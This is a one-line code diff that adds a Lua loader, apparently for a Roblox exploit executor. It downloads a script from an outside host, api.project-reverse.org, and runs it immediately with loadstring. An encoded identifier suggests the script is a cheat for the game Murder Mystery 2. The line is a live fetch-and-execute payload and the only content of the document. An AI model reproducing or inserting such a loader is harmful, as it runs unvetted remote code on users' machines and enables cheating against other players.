@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.project-reverse.org/run/eyJpZCI6ImM5ZWRkOTVhLWFjOTktNGU2OC1hZjE5LWRhZTgzNzNkMGNmMCIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJtbTJvdmVyZHJpdmUifX0"))()
